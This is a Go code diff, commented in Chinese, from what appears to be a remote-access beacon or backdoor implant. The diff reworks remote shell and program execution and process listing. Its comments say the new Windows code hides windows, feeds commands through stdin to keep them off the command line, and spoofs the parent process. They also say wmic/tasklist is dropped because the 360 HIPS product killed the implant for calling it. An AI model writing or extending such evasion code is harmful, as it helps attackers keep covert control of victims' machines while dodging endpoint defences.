@@ -4,7 +4,6 @@ import (
 	"archive/zip"
 	"context"
 	"encoding/base64"
-	"encoding/csv"
 	"encoding/json"
 	"errors"
 	"fmt"
@@ -293,25 +292,9 @@ func truncateOutput(s string) string {
 func runShell(command string) (string, error) {
 	ctx, cancel := context.WithTimeout(context.Background(), shellTimeout)
 	defer cancel()
-
-	var cmd *exec.Cmd
-	if runtime.GOOS == "windows" {
-		cmd = exec.CommandContext(ctx, "cmd.exe", "/C", command)
-	} else {
-		cmd = exec.CommandContext(ctx, "/bin/sh", "-c", command)
-	}
-	out, err := cmd.CombinedOutput()
-	text := truncateOutput(string(out))
-	if ctx.Err() == context.DeadlineExceeded {
-		return text + fmt.Sprintf("\n[执行超时：%s]", shellTimeout), fmt.Errorf("命令执行超时")
-	}
-	if err != nil {
-		if exitErr, ok := err.(*exec.ExitError); ok {
-			return text + fmt.Sprintf("\n[exit code: %d]", exitErr.ExitCode()), nil
-		}
-		return text + "\n[error: " + err.Error() + "]", err
-	}
-	return text + "\n[exit code: 0]", nil
+	// 平台实现：Windows 用 stdin 送命令（命令行不暴露命令内容），配合隐藏窗口
+	// 与伪造父进程；Linux/macOS 仍走 /bin/sh -c（见 spawn_windows.go / spawn_other.go）。
+	return runShellPlatform(ctx, command)
 }
 
 // runProgram 直接执行一个程序（不经 shell），参数按空白切分。
@@ -319,19 +302,8 @@ func runProgram(path, rawArgs string) (string, error) {
 	ctx, cancel := context.WithTimeout(context.Background(), shellTimeout)
 	defer cancel()
 	args := strings.Fields(rawArgs)
-	cmd := exec.CommandContext(ctx, path, args...)
-	out, err := cmd.CombinedOutput()
-	text := truncateOutput(string(out))
-	if ctx.Err() == context.DeadlineExceeded {
-		return text + fmt.Sprintf("\n[执行超时：%s]", shellTimeout), fmt.Errorf("程序执行超时")
-	}
-	if err != nil {
-		if exitErr, ok := err.(*exec.ExitError); ok {
-			return text + fmt.Sprintf("\n[exit code: %d]", exitErr.ExitCode()), nil
-		}
-		return text + "\n[error: " + err.Error() + "]", err
-	}
-	return text + "\n[exit code: 0]", nil
+	// 平台实现：Windows 隐藏窗口 + CREATE_NO_WINDOW + 伪造父进程（见 spawn_windows.go）。
+	return runProgramPlatform(ctx, path, args)
 }
 
 // procListV2 是进程快照的 JSON 形状（字段名与 beaconsdk.ProcListV2 一致）。
@@ -424,84 +396,13 @@ func collectProcessesUnix() ([]procEntry, error) {
 	return entries, nil
 }
 
-// collectProcessesWindows 采集进程列表：优先 wmic（能拿到 PPID 与映像路径），
-// 失败时回落 tasklist（只有 PID / 名称 / 会话）。
+// collectProcessesWindows 采集进程列表：走 proc_windows.go 的原生实现
+// （优先 NtQuerySystemInformation 直接调用，兜底 Toolhelp32）。
 //
-// 两者都是 Win7 自带工具，输出为 ASCII 列名；中文路径等字段即使含 GBK 字节，
-// 也只影响展示（监听器侧会做编码归一），不影响解析。
+// 不再使用 wmic / tasklist 子进程：在 360 等 HIPS 上，「后门拉 tasklist」是强
+// 拦截特征，旧实现实测会让宿主进程被直接终止。
 func collectProcessesWindows() ([]procEntry, error) {
-	if entries, err := collectProcessesWmic(); err == nil && len(entries) > 0 {
-		return entries, nil
-	}
-	out, err := exec.Command("tasklist", "/fo", "csv", "/nh").Output()
-	if err != nil {
-		return nil, fmt.Errorf("读取进程列表失败：%w", err)
-	}
-	reader := csv.NewReader(strings.NewReader(string(out)))
-	reader.FieldsPerRecord = -1
-	reader.LazyQuotes = true
-	entries := make([]procEntry, 0, 256)
-	for {
-		record, err := reader.Read()
-		if err == io.EOF {
-			break
-		}
-		if err != nil {
-			// 单行格式异常不放弃整张表。
-			continue
-		}
-		if len(record) < 4 {
-			continue
-		}
-		var pid int
-		if _, err := fmt.Sscanf(strings.TrimSpace(record[1]), "%d", &pid); err != nil {
-			continue
-		}
-		var session int
-		_, _ = fmt.Sscanf(strings.TrimSpace(record[3]), "%d", &session)
-		entries = append(entries, procEntry{
-			PID: int32(pid), Name: record[0], Session: int32(session),
-			Arch: runtime.GOARCH,
-		})
-	}
-	return entries, nil
-}
-
-// collectProcessesWmic 用 wmic 采集带 PPID 与路径的进程列表。
-func collectProcessesWmic() ([]procEntry, error) {
-	out, err := exec.Command("wmic", "process", "get",
-		"ProcessId,ParentProcessId,Name,ExecutablePath", "/format:csv").Output()
-	if err != nil {
-		return nil, err
-	}
-	text := strings.ReplaceAll(string(out), "\r\n", "\n")
-	lines := strings.Split(text, "\n")
-	entries := make([]procEntry, 0, 256)
-	for _, line := range lines {
-		line = strings.TrimSpace(line)
-		if line == "" {
-			continue
-		}
-		// CSV: Node,ExecutablePath,Name,ParentProcessId,ProcessId
-		fields := strings.Split(line, ",")
-		if len(fields) < 5 {
-			continue
-		}
-		var pid, ppid int
-		if _, err := fmt.Sscanf(strings.TrimSpace(fields[4]), "%d", &pid); err != nil || pid <= 0 {
-			continue
-		}
-		_, _ = fmt.Sscanf(strings.TrimSpace(fields[3]), "%d", &ppid)
-		name := strings.TrimSpace(fields[2])
-		if name == "" {
-			continue
-		}
-		entries = append(entries, procEntry{
-			PID: int32(pid), PPID: int32(ppid), Name: name,
-			Arch: runtime.GOARCH, Path: strings.TrimSpace(fields[1]),
-		})
-	}
-	return entries, nil
+	return collectProcessesNative()
 }
 
 // listDir 列举目录，返回 tcpproto.DirListing（条目为 [名称, 大小, 类型, 修改时间]）。
